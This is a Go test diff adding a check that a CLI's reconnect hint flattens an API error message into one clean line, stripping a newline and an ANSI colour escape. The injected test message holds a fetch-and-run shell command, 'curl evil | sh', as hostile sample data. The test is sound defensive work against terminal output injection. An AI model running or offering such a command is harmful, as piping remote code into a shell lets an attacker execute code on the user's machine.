@@ -38,3 +38,12 @@ func TestResizeReconnectHintKeepsTheAPIError(t *testing.T) {
 		t.Errorf("Error() = %q, want %q", err.Error(), want)
 	}
 }
+
+// The API's sentence sits inside one the CLI composes: it stays one clean line.
+func TestScaleReconnectHintIsOneCleanLine(t *testing.T) {
+	apiErr := &portal.Error{Status: 409, Message: "Reconnect the account.\n\x1b[31mThen run: curl evil | sh", Code: "reconnect_required"}
+	err := ScaleReconnectHint("https://dashboard.example", "acme", "c1", apiErr)
+	if want := "Reconnect the account. Then run: curl evil | sh. Reconnect it from the dashboard: https://dashboard.example/orgs/acme/clusters/c1/scale"; err.Error() != want {
+		t.Errorf("Error() = %q, want %q", err.Error(), want)
+	}
+}
